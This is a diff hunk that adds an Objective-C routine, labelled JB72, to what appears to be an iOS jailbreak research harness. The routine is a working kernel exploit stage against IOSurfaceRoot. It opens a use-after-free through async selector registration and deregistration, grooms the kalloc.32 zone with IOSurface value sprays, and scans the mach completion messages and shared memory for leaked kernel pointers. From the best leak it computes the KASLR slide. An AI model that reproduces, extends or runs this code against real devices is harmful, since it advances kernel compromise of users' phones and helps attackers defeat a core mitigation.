@@ -47923,3 +47923,572 @@ void iosurface_stale_read_kaslr(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
         done(results);
     });
 }
+
+#pragma mark - JB72: Mach msg async leak
+
+void iosurface_mach_msg_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    atomic_store(&g_isr_stop, false);
+    dispatch_async(dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0), ^{
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        log(@"JB72: === Mach Msg Async Leak: IOKit Completion Message Analysis ===");
+
+        typedef void*(*ioscrfn)(void*);
+        typedef uint32_t(*iosgidfn)(void*);
+        typedef void(*iossetvalfn)(void*, void*, void*);
+        typedef void*(*ioscopyvalfn)(void*, void*);
+        typedef void(*iosremvalfn)(void*, void*);
+        typedef void*(*iosbasefn)(void*);
+        typedef int(*ioslockfn)(void*, uint32_t);
+        typedef int(*iosunlockfn)(void*, uint32_t, uint32_t*);
+        typedef size_t(*iossizefn)(void*);
+        typedef int(*iosfn)(unsigned int, uint32_t, const uint64_t*, uint32_t, const void*, size_t, uint64_t*, uint32_t*, void*, size_t*);
+        typedef int(*iosafn)(unsigned int, uint32_t, unsigned int, uint64_t*, uint32_t, const uint64_t*, uint32_t, const void*, size_t, void*, uint32_t*, uint64_t*, uint32_t*);
+        typedef void(*cfrel_fn)(void*);
+        typedef int(*mach_msg_fn)(void*, uint32_t, uint32_t, uint32_t, unsigned int, uint32_t, unsigned int);
+
+        void *iosfh = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
+        if (!iosfh) {
+            log(@"JB72: ERROR: cannot load IOSurface.framework");
+            results[@"verdict"] = @"NO_FRAMEWORK";
+            done(results);
+            return;
+        }
+
+        ioscrfn sym_create = (ioscrfn)dlsym(iosfh, "IOSurfaceCreate");
+        iosgidfn sym_getid = (iosgidfn)dlsym(iosfh, "IOSurfaceGetID");
+        iossetvalfn sym_setval = (iossetvalfn)dlsym(iosfh, "IOSurfaceSetValue");
+        iosremvalfn sym_remval = (iosremvalfn)dlsym(iosfh, "IOSurfaceRemoveValue");
+        iosbasefn sym_getbase = (iosbasefn)dlsym(iosfh, "IOSurfaceGetBaseAddress");
+        ioslockfn sym_lock = (ioslockfn)dlsym(iosfh, "IOSurfaceLock");
+        iosunlockfn sym_unlock = (iosunlockfn)dlsym(iosfh, "IOSurfaceUnlock");
+        iossizefn sym_allocsz = (iossizefn)dlsym(iosfh, "IOSurfaceGetAllocSize");
+        cfrel_fn sym_cfr = (cfrel_fn)dlsym(RTLD_DEFAULT, "CFRelease");
+
+        iosfn sym_call = (iosfn)dlsym(RTLD_DEFAULT, "IOConnectCallMethod");
+        iosafn sym_async = (iosafn)dlsym(RTLD_DEFAULT, "IOConnectCallAsyncMethod");
+        mach_msg_fn sym_mach_msg = (mach_msg_fn)dlsym(RTLD_DEFAULT, "mach_msg");
+
+        log([NSString stringWithFormat:@"JB72: JJ0 mach_msg=%p async=%p getbase=%p",
+             sym_mach_msg, sym_async, sym_getbase]);
+
+        if (!sym_mach_msg) {
+            log(@"JB72: ERROR: cannot resolve mach_msg");
+            results[@"verdict"] = @"NO_MACH_MSG";
+            done(results);
+            return;
+        }
+
+        // JJ0: Create IOSurface + UserClient
+        log(@"JB72: --- JJ0: Setup ---");
+        NSDictionary *surfProps = @{@"IOSurfaceAllocSize": @(16384)};
+        void *surfRef = sym_create ? sym_create((__bridge void *)surfProps) : NULL;
+        uint32_t surfID = surfRef && sym_getid ? sym_getid(surfRef) : 0;
+
+        log([NSString stringWithFormat:@"JB72: JJ0 surfRef=%p surfID=%u", surfRef, surfID]);
+        results[@"jj0_surfID"] = @(surfID);
+
+        if (!surfRef || surfID == 0) {
+            results[@"verdict"] = @"NO_SURFACE";
+            done(results);
+            return;
+        }
+
+        typedef void*(*matchfn)(const char*);
+        typedef unsigned int(*getfn)(unsigned int, void*);
+        typedef int(*openfn)(unsigned int, unsigned int, uint32_t, unsigned int*);
+        typedef int(*closefn)(unsigned int);
+
+        matchfn sym_match = (matchfn)dlsym(RTLD_DEFAULT, "IOServiceMatching");
+        getfn sym_get = (getfn)dlsym(RTLD_DEFAULT, "IOServiceGetMatchingService");
+        openfn sym_open = (openfn)dlsym(RTLD_DEFAULT, "IOServiceOpen");
+        closefn sym_sc = (closefn)dlsym(RTLD_DEFAULT, "IOServiceClose");
+
+        unsigned int conn = 0;
+        {
+            void *md = sym_match("IOSurfaceRoot");
+            unsigned int svc = sym_get(0, md);
+            int okr = sym_open(svc, mach_task_self(), 0, &conn);
+            log([NSString stringWithFormat:@"JB72: JJ0 conn=%u okr=0x%x", conn, (unsigned)okr]);
+        }
+
+        if (!conn) {
+            results[@"verdict"] = @"NO_CONNECTION";
+            if (surfRef && sym_cfr) sym_cfr(surfRef);
+            done(results);
+            return;
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // JJ1: Baseline — read async completion message from a normal sel17 registration
+        log(@"JB72: --- JJ1: Baseline async msg from sel17 ---");
+        int jj1_kptrs = 0;
+        uint64_t jj1_leaked = 0;
+        int jj1_msgSize = 0;
+        {
+            unsigned int wp1 = 0;
+            mach_port_allocate(mach_task_self(), 1, &wp1);
+
+            uint64_t regIn[3] = {surfID, 0xAAAA111100000000ULL, 0};
+            int r17 = jb41_callSel(conn, 17, regIn, 24, 1, wp1, sym_call, sym_async);
+            log([NSString stringWithFormat:@"JB72: JJ1 r17=0x%x", (unsigned)r17]);
+
+            usleep(50000);
+            uint8_t msgBuf[512];
+            memset(msgBuf, 0, 512);
+            int mr = sym_mach_msg(msgBuf, 0x2 | 0x100, 0, 512, wp1, 1000, 0);
+            log([NSString stringWithFormat:@"JB72: JJ1 mach_msg recv kr=0x%x", (unsigned)mr]);
+
+            if (mr == 0) {
+                jj1_msgSize = *(uint32_t *)(msgBuf + 4);
+                log([NSString stringWithFormat:@"JB72: JJ1 msgSize=%d", jj1_msgSize]);
+
+                NSMutableString *hexDump = [NSMutableString stringWithString:@"JB72: JJ1 raw: "];
+                int dumpLen = jj1_msgSize < 128 ? jj1_msgSize : 128;
+                for (int i = 0; i < dumpLen; i++) {
+                    [hexDump appendFormat:@"%02x", msgBuf[i]];
+                    if ((i & 3) == 3) [hexDump appendString:@" "];
+                }
+                log(hexDump);
+
+                for (int off = 0; off + 8 <= jj1_msgSize && off + 8 <= 512; off += 4) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, msgBuf + off, 8);
+                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        jj1_kptrs++;
+                        if (!jj1_leaked) jj1_leaked = qw;
+                        log([NSString stringWithFormat:@"JB72: !! JJ1 KPTR off=%d val=0x%llx", off, qw]);
+                    }
+                    if ((qw & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
+                        jj1_kptrs++;
+                        if (!jj1_leaked) jj1_leaked = qw;
+                        log([NSString stringWithFormat:@"JB72: !! JJ1 HEAP off=%d val=0x%llx", off, qw]);
+                    }
+                }
+
+                results[@"jj1_msgSize"] = @(jj1_msgSize);
+                results[@"jj1_kptrs"] = @(jj1_kptrs);
+                if (jj1_leaked) results[@"jj1_leaked"] = [NSString stringWithFormat:@"0x%llx", jj1_leaked];
+            } else {
+                log([NSString stringWithFormat:@"JB72: JJ1 no msg received (kr=0x%x)", (unsigned)mr]);
+                results[@"jj1_msgSize"] = @(0);
+            }
+
+            for (int drain = 0; drain < 5; drain++) {
+                memset(msgBuf, 0, 512);
+                int mr2 = sym_mach_msg(msgBuf, 0x2 | 0x100, 0, 512, wp1, 100, 0);
+                if (mr2 != 0) break;
+                int sz2 = *(uint32_t *)(msgBuf + 4);
+                log([NSString stringWithFormat:@"JB72: JJ1 extra msg #%d size=%d", drain, sz2]);
+            }
+
+            jb41_callSel(conn, 18, regIn, 24, 0, wp1, sym_call, sym_async);
+            jb41_dropPort(wp1);
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // JJ2: UAF + zone exhaust + groom + re-register — compare async msg to baseline
+        log(@"JB72: --- JJ2: UAF + 32B groom + async msg analysis ---");
+        int jj2_kptrs = 0;
+        uint64_t jj2_leaked = 0;
+        int jj2_differs = 0;
+        {
+            unsigned int wp2 = 0;
+            mach_port_allocate(mach_task_self(), 1, &wp2);
+
+            // Phase A: Zone exhaustion
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 1024; i++) {
+                    NSString *key = [NSString stringWithFormat:@"zx_%04d", i];
+                    uint8_t val[32];
+                    memset(val, 0xEE, 32);
+                    val[0] = (uint8_t)(i & 0xFF);
+                    val[1] = (uint8_t)((i >> 8) & 0xFF);
+                    NSData *data = [NSData dataWithBytes:val length:32];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+                log(@"JB72: JJ2 zone exhaustion: 1024 x 32B pre-spray");
+            }
+
+            // Phase B: UAF
+            uint64_t regIn[3] = {surfID, 0xBBBB222200000000ULL, 0};
+            int rReg = jb41_callSel(conn, 17, regIn, 24, 1, wp2, sym_call, sym_async);
+
+            usleep(50000);
+            uint8_t baseMsg[512];
+            memset(baseMsg, 0, 512);
+            sym_mach_msg(baseMsg, 0x2 | 0x100, 0, 512, wp2, 1000, 0);
+            int baseSize = *(uint32_t *)(baseMsg + 4);
+
+            int rDereg = jb41_callSel(conn, 18, regIn, 24, 0, wp2, sym_call, sym_async);
+            log([NSString stringWithFormat:@"JB72: JJ2 reg=0x%x dereg=0x%x baseMsgSz=%d", (unsigned)rReg, (unsigned)rDereg, baseSize]);
+
+            // Phase C: Groom — 512 x 32B to reclaim freed slot
+            if (sym_setval && surfRef) {
+                for (int i = 0; i < 512; i++) {
+                    NSString *key = [NSString stringWithFormat:@"gr_%03d", i];
+                    uint8_t val[32];
+                    memset(val, 0, 32);
+                    val[0] = 0x72;
+                    val[1] = (uint8_t)(i & 0xFF);
+                    val[2] = (uint8_t)((i >> 8) & 0xFF);
+                    NSData *data = [NSData dataWithBytes:val length:32];
+                    sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                }
+                log(@"JB72: JJ2 groomed 512 x 32B");
+            }
+
+            // Phase D: Re-register — lands in reclaimed slot
+            uint64_t regIn2[3] = {surfID, 0xCCCC333300000000ULL, 0};
+            int rStale = jb41_callSel(conn, 17, regIn2, 24, 1, wp2, sym_call, sym_async);
+            log([NSString stringWithFormat:@"JB72: JJ2 re-register=0x%x", (unsigned)rStale]);
+
+            // Phase E: Receive the re-registration's async completion msg
+            usleep(50000);
+            uint8_t staleMsg[512];
+            memset(staleMsg, 0, 512);
+            int mr = sym_mach_msg(staleMsg, 0x2 | 0x100, 0, 512, wp2, 1000, 0);
+            log([NSString stringWithFormat:@"JB72: JJ2 stale mach_msg kr=0x%x", (unsigned)mr]);
+
+            if (mr == 0) {
+                int staleSize = *(uint32_t *)(staleMsg + 4);
+                log([NSString stringWithFormat:@"JB72: JJ2 stale msgSize=%d", staleSize]);
+
+                NSMutableString *hexDump = [NSMutableString stringWithString:@"JB72: JJ2 stale raw: "];
+                int dumpLen = staleSize < 128 ? staleSize : 128;
+                for (int i = 0; i < dumpLen; i++) {
+                    [hexDump appendFormat:@"%02x", staleMsg[i]];
+                    if ((i & 3) == 3) [hexDump appendString:@" "];
+                }
+                log(hexDump);
+
+                if (staleSize != baseSize) {
+                    jj2_differs = 1;
+                    log([NSString stringWithFormat:@"JB72: JJ2 SIZE DIFFERS base=%d stale=%d", baseSize, staleSize]);
+                }
+                int cmpLen = staleSize < baseSize ? staleSize : baseSize;
+                if (cmpLen > 512) cmpLen = 512;
+                for (int i = 24; i < cmpLen; i++) {
+                    if (staleMsg[i] != baseMsg[i]) {
+                        jj2_differs = 1;
+                        log([NSString stringWithFormat:@"JB72: JJ2 DIFF at off=%d base=0x%02x stale=0x%02x", i, baseMsg[i], staleMsg[i]]);
+                        break;
+                    }
+                }
+
+                for (int off = 0; off + 8 <= staleSize && off + 8 <= 512; off += 4) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, staleMsg + off, 8);
+                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        jj2_kptrs++;
+                        if (!jj2_leaked) jj2_leaked = qw;
+                        log([NSString stringWithFormat:@"JB72: !! JJ2 KPTR off=%d val=0x%llx", off, qw]);
+                    }
+                    if ((qw & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
+                        jj2_kptrs++;
+                        if (!jj2_leaked) jj2_leaked = qw;
+                        log([NSString stringWithFormat:@"JB72: !! JJ2 HEAP off=%d val=0x%llx", off, qw]);
+                    }
+                }
+
+                results[@"jj2_staleSize"] = @(staleSize);
+                results[@"jj2_differs"] = @(jj2_differs);
+            }
+
+            results[@"jj2_kptrs"] = @(jj2_kptrs);
+            if (jj2_leaked) results[@"jj2_leaked"] = [NSString stringWithFormat:@"0x%llx", jj2_leaked];
+
+            jb41_callSel(conn, 18, regIn2, 24, 0, wp2, sym_call, sym_async);
+            if (sym_remval && surfRef) {
+                for (int i = 0; i < 512; i++) {
+                    NSString *key = [NSString stringWithFormat:@"gr_%03d", i];
+                    sym_remval(surfRef, (__bridge void *)key);
+                }
+                for (int i = 0; i < 1024; i++) {
+                    NSString *key = [NSString stringWithFormat:@"zx_%04d", i];
+                    sym_remval(surfRef, (__bridge void *)key);
+                }
+            }
+            jb41_dropPort(wp2);
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // JJ3: IOSurface shared memory scan — map surface and look for kernel data
+        log(@"JB72: --- JJ3: IOSurface shmem scan ---");
+        int jj3_kptrs = 0;
+        uint64_t jj3_leaked = 0;
+        {
+            unsigned int wp3 = 0;
+            mach_port_allocate(mach_task_self(), 1, &wp3);
+
+            int lockRet = sym_lock ? sym_lock(surfRef, 0) : -1;
+            void *base = sym_getbase ? sym_getbase(surfRef) : NULL;
+            size_t allocSz = sym_allocsz ? sym_allocsz(surfRef) : 0;
+            log([NSString stringWithFormat:@"JB72: JJ3 lock=0x%x base=%p allocSz=%zu",
+                 (unsigned)lockRet, base, allocSz]);
+
+            if (base && allocSz > 0) {
+                int pre_kptrs = 0;
+                const uint8_t *mem = (const uint8_t *)base;
+                for (size_t off = 0; off + 8 <= allocSz; off += 8) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, mem + off, 8);
+                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) pre_kptrs++;
+                }
+                log([NSString stringWithFormat:@"JB72: JJ3 pre-UAF scan: %d kptrs in %zu bytes", pre_kptrs, allocSz]);
+
+                uint64_t regIn[3] = {surfID, 0xDDDD444400000000ULL, 0};
+                jb41_callSel(conn, 17, regIn, 24, 1, wp3, sym_call, sym_async);
+                jb41_callSel(conn, 18, regIn, 24, 0, wp3, sym_call, sym_async);
+
+                if (sym_setval) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"sh_%03d", i];
+                        uint8_t val[32];
+                        memset(val, 0xDD, 32);
+                        NSData *data = [NSData dataWithBytes:val length:32];
+                        sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                    }
+                }
+
+                int post_kptrs = 0;
+                for (size_t off = 0; off + 8 <= allocSz; off += 8) {
+                    uint64_t qw = 0;
+                    memcpy(&qw, mem + off, 8);
+                    if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                        post_kptrs++;
+                        if (!jj3_leaked) jj3_leaked = qw;
+                        log([NSString stringWithFormat:@"JB72: !! JJ3 SHMEM KPTR off=%zu val=0x%llx", off, qw]);
+                    }
+                }
+                log([NSString stringWithFormat:@"JB72: JJ3 post-UAF scan: %d kptrs (pre=%d)", post_kptrs, pre_kptrs]);
+                jj3_kptrs = post_kptrs - pre_kptrs;
+
+                if (sym_remval) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"sh_%03d", i];
+                        sym_remval(surfRef, (__bridge void *)key);
+                    }
+                }
+                jb41_callSel(conn, 18, regIn, 24, 0, wp3, sym_call, sym_async);
+            }
+
+            if (sym_unlock) {
+                uint32_t seed = 0;
+                sym_unlock(surfRef, 0, &seed);
+            }
+
+            results[@"jj3_kptrs"] = @(jj3_kptrs);
+            if (jj3_leaked) results[@"jj3_leaked"] = [NSString stringWithFormat:@"0x%llx", jj3_leaked];
+            jb41_dropPort(wp3);
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // JJ4: Cross-connection — register on conn1, deregister, re-register on conn2
+        log(@"JB72: --- JJ4: Cross-connection async msg ---");
+        int jj4_kptrs = 0;
+        uint64_t jj4_leaked = 0;
+        {
+            unsigned int conn2 = 0;
+            {
+                void *md2 = sym_match("IOSurfaceRoot");
+                unsigned int svc2 = sym_get(0, md2);
+                sym_open(svc2, mach_task_self(), 0, &conn2);
+            }
+            log([NSString stringWithFormat:@"JB72: JJ4 conn2=%u", conn2]);
+
+            if (conn2) {
+                unsigned int wp4a = 0;
+                unsigned int wp4b = 0;
+                mach_port_allocate(mach_task_self(), 1, &wp4a);
+                mach_port_allocate(mach_task_self(), 1, &wp4b);
+
+                uint64_t regIn[3] = {surfID, 0xEEEE555500000000ULL, 0};
+                jb41_callSel(conn, 17, regIn, 24, 1, wp4a, sym_call, sym_async);
+                usleep(50000);
+                uint8_t drnBuf[512];
+                sym_mach_msg(drnBuf, 0x2 | 0x100, 0, 512, wp4a, 500, 0);
+
+                jb41_callSel(conn, 18, regIn, 24, 0, wp4a, sym_call, sym_async);
+
+                if (sym_setval && surfRef) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"cc_%03d", i];
+                        uint8_t val[32];
+                        memset(val, 0xFF, 32);
+                        val[0] = (uint8_t)(i & 0xFF);
+                        NSData *data = [NSData dataWithBytes:val length:32];
+                        sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                    }
+                }
+
+                uint64_t regIn2[3] = {surfID, 0xFFFF666600000000ULL, 0};
+                int r2 = jb41_callSel(conn2, 17, regIn2, 24, 1, wp4b, sym_call, sym_async);
+                log([NSString stringWithFormat:@"JB72: JJ4 conn2 reg=0x%x", (unsigned)r2]);
+
+                usleep(50000);
+                uint8_t crossMsg[512];
+                memset(crossMsg, 0, 512);
+                int mr = sym_mach_msg(crossMsg, 0x2 | 0x100, 0, 512, wp4b, 1000, 0);
+
+                if (mr == 0) {
+                    int csz = *(uint32_t *)(crossMsg + 4);
+                    log([NSString stringWithFormat:@"JB72: JJ4 cross msg size=%d", csz]);
+
+                    NSMutableString *hexDump = [NSMutableString stringWithString:@"JB72: JJ4 cross raw: "];
+                    int dumpLen = csz < 128 ? csz : 128;
+                    for (int i = 0; i < dumpLen; i++) {
+                        [hexDump appendFormat:@"%02x", crossMsg[i]];
+                        if ((i & 3) == 3) [hexDump appendString:@" "];
+                    }
+                    log(hexDump);
+
+                    for (int off = 0; off + 8 <= csz && off + 8 <= 512; off += 4) {
+                        uint64_t qw = 0;
+                        memcpy(&qw, crossMsg + off, 8);
+                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                            jj4_kptrs++;
+                            if (!jj4_leaked) jj4_leaked = qw;
+                            log([NSString stringWithFormat:@"JB72: !! JJ4 CROSS_KPTR off=%d val=0x%llx", off, qw]);
+                        }
+                        if ((qw & 0xFFFFFFF000000000ULL) == 0xFFFFFFE000000000ULL) {
+                            jj4_kptrs++;
+                            if (!jj4_leaked) jj4_leaked = qw;
+                            log([NSString stringWithFormat:@"JB72: !! JJ4 CROSS_HEAP off=%d val=0x%llx", off, qw]);
+                        }
+                    }
+                }
+
+                results[@"jj4_kptrs"] = @(jj4_kptrs);
+                if (jj4_leaked) results[@"jj4_leaked"] = [NSString stringWithFormat:@"0x%llx", jj4_leaked];
+
+                jb41_callSel(conn2, 18, regIn2, 24, 0, wp4b, sym_call, sym_async);
+                if (sym_remval && surfRef) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"cc_%03d", i];
+                        sym_remval(surfRef, (__bridge void *)key);
+                    }
+                }
+                sym_sc(conn2);
+                jb41_dropPort(wp4a);
+                jb41_dropPort(wp4b);
+            }
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
+
+        // JJ5: Varied spray sizes in kalloc.32 bucket + CopyValue byte check
+        log(@"JB72: --- JJ5: Varied spray sizes + CopyValue check ---");
+        int jj5_kptrs = 0;
+        uint64_t jj5_leaked = 0;
+        {
+            unsigned int wp5 = 0;
+            mach_port_allocate(mach_task_self(), 1, &wp5);
+
+            ioscopyvalfn sym_copyval = (ioscopyvalfn)dlsym(iosfh, "IOSurfaceCopyValue");
+            int trySizes[] = {8, 16, 24, 28};
+            for (int si = 0; si < 4; si++) {
+                if (isr_stopped()) break;
+                int sz = trySizes[si];
+                log([NSString stringWithFormat:@"JB72: JJ5 trying spray size=%d", sz]);
+
+                uint64_t regIn[3] = {surfID, 0x7200000000000000ULL | (uint64_t)sz, 0};
+                jb41_callSel(conn, 17, regIn, 24, 1, wp5, sym_call, sym_async);
+                usleep(10000);
+                uint8_t drnBuf[512];
+                sym_mach_msg(drnBuf, 0x2 | 0x100, 0, 512, wp5, 200, 0);
+                jb41_callSel(conn, 18, regIn, 24, 0, wp5, sym_call, sym_async);
+
+                if (sym_setval && surfRef) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"vs%d_%03d", sz, i];
+                        uint8_t val[32];
+                        memset(val, 0, 32);
+                        val[0] = 0x72;
+                        val[1] = (uint8_t)sz;
+                        val[2] = (uint8_t)(i & 0xFF);
+                        NSData *data = [NSData dataWithBytes:val length:sz];
+                        sym_setval(surfRef, (__bridge void *)key, (__bridge void *)data);
+                    }
+                }
+
+                if (sym_copyval && surfRef) {
+                    for (int i = 0; i < 512; i += 16) {
+                        NSString *key = [NSString stringWithFormat:@"vs%d_%03d", sz, i];
+                        void *v = sym_copyval(surfRef, (__bridge void *)key);
+                        if (v) {
+                            if ([(__bridge id)v isKindOfClass:[NSData class]]) {
+                                NSData *d = (__bridge NSData *)v;
+                                const uint8_t *bytes = (const uint8_t *)[d bytes];
+                                NSUInteger len = [d length];
+                                if ((int)len != sz) {
+                                    log([NSString stringWithFormat:@"JB72: JJ5 SIZE MISMATCH set=%d got=%lu key=%@",
+                                         sz, (unsigned long)len, key]);
+                                    jj5_kptrs++;
+                                }
+                                int differs = 0;
+                                if (len >= 3 && (bytes[0] != 0x72 || bytes[1] != (uint8_t)sz)) differs = 1;
+                                if (differs) {
+                                    log([NSString stringWithFormat:@"JB72: JJ5 CONTENT DIFFERS sz=%d key=%@ b0=0x%02x%02x%02x%02x len=%lu",
+                                         sz, key, bytes[0], bytes[1], bytes[2], bytes[3], (unsigned long)len]);
+                                    for (NSUInteger off = 0; off + 8 <= len; off += 4) {
+                                        uint64_t qw = 0;
+                                        memcpy(&qw, bytes + off, 8);
+                                        if ((qw & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
+                                            jj5_kptrs++;
+                                            if (!jj5_leaked) jj5_leaked = qw;
+                                            log([NSString stringWithFormat:@"JB72: !! JJ5 KPTR sz=%d off=%lu val=0x%llx",
+                                                 sz, (unsigned long)off, qw]);
+                                        }
+                                    }
+                                }
+                            }
+                            sym_cfr(v);
+                        }
+                    }
+                }
+
+                jb41_callSel(conn, 18, regIn, 24, 0, wp5, sym_call, sym_async);
+                if (sym_remval && surfRef) {
+                    for (int i = 0; i < 512; i++) {
+                        NSString *key = [NSString stringWithFormat:@"vs%d_%03d", sz, i];
+                        sym_remval(surfRef, (__bridge void *)key);
+                    }
+                }
+            }
+
+            results[@"jj5_kptrs"] = @(jj5_kptrs);
+            if (jj5_leaked) results[@"jj5_leaked"] = [NSString stringWithFormat:@"0x%llx", jj5_leaked];
+            jb41_dropPort(wp5);
+        }
+
+        // Verdict
+        int total_kptrs = jj1_kptrs + jj2_kptrs + jj3_kptrs + jj4_kptrs + jj5_kptrs;
+        uint64_t best = jj1_leaked ? jj1_leaked : (jj2_leaked ? jj2_leaked : (jj3_leaked ? jj3_leaked : (jj4_leaked ? jj4_leaked : jj5_leaked)));
+        NSString *verdict = @"NO_LEAK";
+        if (total_kptrs > 0) {
+            uint64_t slide = 0;
+            if (best) {
+                uint64_t unslid = 0xFFFFFE0007004000ULL;
+                slide = (best & ~0x3FFFULL) - unslid;
+            }
+            verdict = [NSString stringWithFormat:@"KPTR_%d_best_0x%llx_slide_0x%llx_j1_%d_j2_%d_j3_%d_j4_%d_j5_%d",
+                       total_kptrs, best, slide, jj1_kptrs, jj2_kptrs, jj3_kptrs, jj4_kptrs, jj5_kptrs];
+        } else if (jj2_differs) {
+            verdict = [NSString stringWithFormat:@"MSG_DIFFERS_NO_KPTR_%u", surfID];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_LEAK_MACHMSG_%u", surfID];
+        }
+
+        results[@"verdict"] = verdict;
+        log([NSString stringWithFormat:@"JB72: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB72-machmsg-checkpoint.json", results);
+
+        sym_sc(conn);
+        if (surfRef && sym_cfr) sym_cfr(surfRef);
+        done(results);
+    });
+}
